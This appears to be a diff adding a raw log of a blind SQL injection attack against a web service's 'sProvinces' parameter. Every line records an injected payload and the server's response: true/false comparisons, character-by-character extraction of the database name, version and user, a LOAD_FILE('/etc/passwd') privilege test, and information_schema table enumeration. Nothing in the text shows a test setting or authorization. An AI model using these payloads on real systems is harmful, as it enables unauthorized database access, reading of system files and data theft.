@@ -1,0 +1,12 @@
+REQ FALSE 200 23588 dt 1.06 | {"bOk":true,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR ('1'='2","raOut":[{"SRC__key":3
+REQ TRUE 200 97128 dt 0.49 | {"bOk":true,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR ('1'='1","raOut":[{"SRC__key":2
+REQ dbchar 200 114 dt 0.17 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR (SUBSTRING(database(),1,1)='s"
+REQ dbchar2 200 115 dt 0.16 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR (SUBSTRING(database(),1,2)='se
+REQ ver 200 113 dt 0.15 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR (SUBSTRING(@@version,1,1)='8",
+REQ ver5 200 113 dt 0.15 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR (SUBSTRING(@@version,1,1)='5",
+REQ usr 200 113 dt 0.15 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR (SUBSTRING(user(),1,4)='seed",
+REQ filepriv 200 124 dt 0.17 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR (LOAD_FILE('\/etc\/passwd') IS
+REQ tbl_seeds 200 163 dt 0.16 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR ((SELECT COUNT(*) FROM informa
+REQ tbl_config 200 169 dt 0.16 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR ((SELECT COUNT(*) FROM informa
+REQ ntables 200 168 dt 0.17 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR ((SELECT COUNT(*) FROM informa
+DONE
